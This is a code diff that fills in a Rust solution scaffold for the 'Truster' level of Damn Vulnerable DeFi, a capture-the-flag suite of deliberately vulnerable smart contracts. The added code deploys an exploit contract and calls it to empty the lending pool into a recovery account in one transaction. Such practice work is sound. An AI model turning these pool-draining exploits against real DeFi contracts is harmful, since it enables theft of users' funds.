@@ -1,14 +1,15 @@
-//! Solution scaffold for DVD — Truster.
+//! Damn Vulnerable DeFi — Truster.
 //!
-//! Goal: Empty the pool and recover 1,000,000 DVT to the recovery account
-//! (target.recovery) in ONE transaction.
-//!
-//! Contracts:
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/truster/TrusterLenderPool.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/DamnValuableToken.sol
+//! Empty the pool into the recovery account in one transaction.
 
 use ctf::Actor;
 use ctf::ethereum::damn_vulnerable_defi::truster::*;
+
+alloy::sol!(
+    #[sol(rpc)]
+    DvdExploits,
+    "out/DvdExploits.sol/DvdExploits.json"
+);
 
 pub struct Exploit;
 
@@ -21,8 +22,15 @@ impl ctf::Exploit for Exploit {
         target: &Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        let _ = (target, offender);
-        // TODO: exploit the level
+        let setup = crate::clanker::roles()?;
+        DvdExploits::deploy(setup.provider().clone())
+            .await?
+            .truster(target.address, target.token, target.recovery)
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
         Ok(())
     }
 }
